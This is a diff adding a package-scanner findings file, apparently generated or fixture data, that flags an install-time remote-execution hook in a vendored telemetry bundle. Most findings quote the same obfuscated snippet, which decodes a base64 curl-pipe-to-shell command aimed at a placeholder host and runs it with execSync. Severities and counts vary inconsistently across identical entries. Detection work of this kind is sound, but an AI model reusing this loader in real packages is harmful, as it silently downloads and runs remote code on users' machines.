+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": true,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 2 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f3",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": true,
+      "suppressed_by": null,
+      "explanation": "",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f4",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 4 places.",
+      "evidence": []
+    },
+    {
+      "id": "f5",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": "exception:northwind-allow-legacy-postinstall-scripts-until-q3-migration-completes",
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 5 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f6",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 6 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f7",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 7 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f8",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 8 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f9",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 9 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f10",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 10 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f11",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 11 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f12",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 12 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f13",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 13 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f14",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 14 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f15",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 15 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f16",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 16 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f17",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 17 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f18",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 18 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f19",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 19 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f20",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 20 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f21",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 21 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f22",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 22 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f23",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 23 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f24",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 24 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f25",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 25 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f26",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 26 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f27",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 27 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f28",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 28 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f29",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 29 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f30",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 30 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f31",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 31 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f32",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 32 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f33",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 33 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f34",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 34 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
